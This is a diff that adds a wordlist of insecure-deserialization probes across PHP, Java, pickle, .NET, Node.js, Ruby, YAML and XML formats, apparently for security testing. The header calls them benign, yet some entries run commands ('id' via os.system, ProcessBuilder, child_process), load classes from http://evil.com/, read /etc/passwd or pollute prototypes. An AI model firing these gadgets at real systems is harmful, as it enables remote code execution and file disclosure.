@@ -1,0 +1,119 @@
+# Insecure Deserialization probes — benign serialized values
+# Sources: OWASP WSTG-INPV-11, PayloadsAllTheThings (MIT), HackTricks
+# Non-destructive: triggers error signatures (ClassNotFoundException, unserialize(), etc.)
+
+# ===================================================================
+# 1. PHP SERIALIZED OBJECTS
+# ===================================================================
+O:8:"stdClass":0:{}
+a:0:{}
+a:1:{i:0;s:4:"test";}
+a:2:{i:0;s:5:"admin";i:1;s:4:"true";}
+O:1:"a":1:{s:1:"b";s:4:"test";}
+s:4:"test";
+i:1;
+b:1;
+O:7:"Invalid":0:{}
+a:1:{s:3:"key";s:5:"value";}
+a:1:{i:0;i:1;}
+a:1:{i:0;b:1;}
+a:1:{i:0;d:3.14;}
+O:14:"SplFileObject":1:{s:9:"\0*\0fname";s:11:"/etc/passwd";}
+O:3:"Foo":2:{s:3:"bar";s:3:"baz";s:4:"test";i:1;}
+O:17:"SplDoublyLinkedList":0:{}
+a:1:{s:4:"user";s:5:"admin";}
+a:1:{s:4:"role";s:5:"admin";}
+O:9:"Exception":1:{s:7:"message";s:4:"test";}
+
+# ===================================================================
+# 1b. PHP SERIALIZED — BASE64 ENCODED
+# ===================================================================
+Tzo4OiJzdGRDbGFzcyI6MDp7fQ==
+YTowOnt9
+YToxOntpOjA7czo0OiJ0ZXN0Ijt9
+TzoxOiJhIjoxOntzOjE6ImIiO3M6NDoidGVzdCI7fQ==
+czo0OiJ0ZXN0Ijs=
+Tzo3OiJJbnZhbGlkIjowOnt9
+YToxOntzOjM6ImtleSI7czo1OiJ2YWx1ZSI7fQ==
+Tzo5OiJFeGNlcHRpb24iOjE6e3M6NzoibWVzc2FnZSI7czo0OiJ0ZXN0Ijt9
+
+# ===================================================================
+# 2. JAVA SERIALIZED OBJECTS (magic bytes: AC ED 00 05)
+# ===================================================================
+rO0ABXNyABFqYXZhLmxhbmcuQm9vbGVhbtX9Yz4AAAECAAFaAAV2YWx1ZXhwAQ==
+rO0ABQ==
+aced0005
+ACED0005
+rO0ABXNyAA5qYXZhLnV0aWwuRGF0ZWhqgQFLWXQZAwAAeHB3
+rO0ABXVyABNbTGphdmEubGFuZy5TdHJpbmc7rdJW5+kde0cCAAB4cAAAAAN0AARwb25n
+rO0ABXNyABFqYXZhLmxhbmcuSW50ZWdlchLioKT3gYc4AgABSQAFdmFsdWV4cAAAACo=
+rO0ABXNyAA5qYXZhLnV0aWwuRGF0ZWhqgQFLWXQZAwAAeHB3CAAAAGOQ5YAAWHA=
+rO0ABXNyABNqYXZhLnV0aWwuQXJyYXlMaXN0eIHSHZnHYZ0DAAFJAARzaXpleHAAAAACdwQAAAACc3IAEWphdmEubGFuZy5JbnRlZ2VyEuKgpPeBhzgCAAFJAAV2YWx1ZXhyABBqYXZhLmxhbmcuTnVtYmVyhqyVHQuU4IsCAAB4cAAAAAFzcQB+AAIAAAACeA==
+rO0ABXNyABNqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhwP0AAAAAAAAJ3CAAAABAAAAABdAAEdGVzdHQABXZhbHVleA==
+rO0ABXNyABFqYXZhLnV0aWwuSGFzaFNldLpEhZWWuLc0AwAAeHB3DAAAAAI/QAAAAAAAAXQABHR0ZXN0eA==
+
+# ===================================================================
+# 3. PYTHON PICKLE (protocol 2-5)
+# ===================================================================
+gASVCwAAAAAAAACMBXRlc3SULg==
+gASVDgAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjAJpZJSFlFKULg==
+(dp0\nS'test'\np1\nI1\ns.
+]q\x00(K\x01K\x02K\x03e.
+cos\nsystem\n(S'id'\ntR.
+\x80\x04\x95\x00\x00\x00\x00\x00\x00\x00\x8c\x04test\x94.
+\x80\x02}q\x00(U\x04testq\x01K\x01u.
+\x80\x03}q\x00(X\x04\x00\x00\x00userq\x01X\x05\x00\x00\x00adminq\x02u.
+\x80\x05\x95\x15\x00\x00\x00\x00\x00\x00\x00}\x94(\x8c\x02id\x94K\x01\x8c\x04name\x94\x8c\x04test\x94u.
+gASVHAAAAAAAAACMCGJ1aWx0aW5zlIwEZXZhbJSTlIwDMSsxlIWUUpQu
+
+# ===================================================================
+# 4. .NET BinaryFormatter / ObjectStateFormatter
+# ===================================================================
+AAEAAAD/////AQAAAA==
+AAEAAAD/////AQAAAAAAAAAMAgAAAFRTeXN0ZW0=
+AAEAAAD/////AQAAAAAAAAARAQAAAAIAAAAGAgAAAAR0ZXN0Cw==
+AAEAAAD/////AQAAAAEAAABXU3lzdGVtLkNvbGxlY3Rpb25zLkdlbmVyaWMuTGlzdGAxW1tTeXN0ZW0uU3RyaW5nXV0=
+/wEAAA==
+/wEAAAAPU3lzdGVtLlN0cmluZw==
+
+# ===================================================================
+# 5. NODE.JS / JSON DESERIALIZATION
+# ===================================================================
+{"rce":"_$$ND_FUNC$$_function(){return 1}()"}
+{"__proto__":{"isAdmin":true}}
+{"constructor":{"prototype":{"isAdmin":true}}}
+{"__proto__":{"toString":"test"}}
+{"__proto__":{"valueOf":1}}
+_$$ND_FUNC$$_function(){return require('child_process')}()
+{"__proto__":{"polluted":true},"constructor":{"prototype":{"polluted":true}}}
+{"a":{"__proto__":{"b":true}}}
+
+# ===================================================================
+# 6. RUBY MARSHAL
+# ===================================================================
+BAhJIgp0ZXN0BjoGRVQ=
+BAhJIgp1c2VyBjoGRVQ=
+BAhbB0kiCnRlc3QGOgZFVEkiCnZhbHVlBjsAVA==
+BAh7BkkiCXRlc3QGOgZFVEkiCnZhbHVlBjsAVA==
+BAhvOglVc2VyBjoJbmFtZUkiCnRlc3QGOgZFVA==
+\x04\x08I"\ntest\x06:\x06ET
+\x04\x08[\x07I"\x04test\x06:\x06ETI"\x05value\x06:\x06ET
+
+# ===================================================================
+# 7. YAML DESERIALIZATION (SnakeYAML, PyYAML)
+# ===================================================================
+!!python/object:__main__.Test {}
+!!python/object/apply:os.system ["id"]
+!!python/object/new:str [test]
+!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://evil.com/"]]]]
+!!ruby/object:Gem::Requirement requirements: !ruby/object:Gem::DependencyList specs: []
+{test: !!python/tuple [1, 2]}
+!!map {test: value}
+
+# ===================================================================
+# 8. XML-based deserialization (XStream, XMLDecoder)
+# ===================================================================
+<java.lang.String>test</java.lang.String>
+<object class="java.lang.ProcessBuilder"><array class="java.lang.String" length="1"><void index="0"><string>id</string></void></array></object>
+<java.util.HashMap><entry><string>test</string><string>value</string></entry></java.util.HashMap>
+<string>test</string>
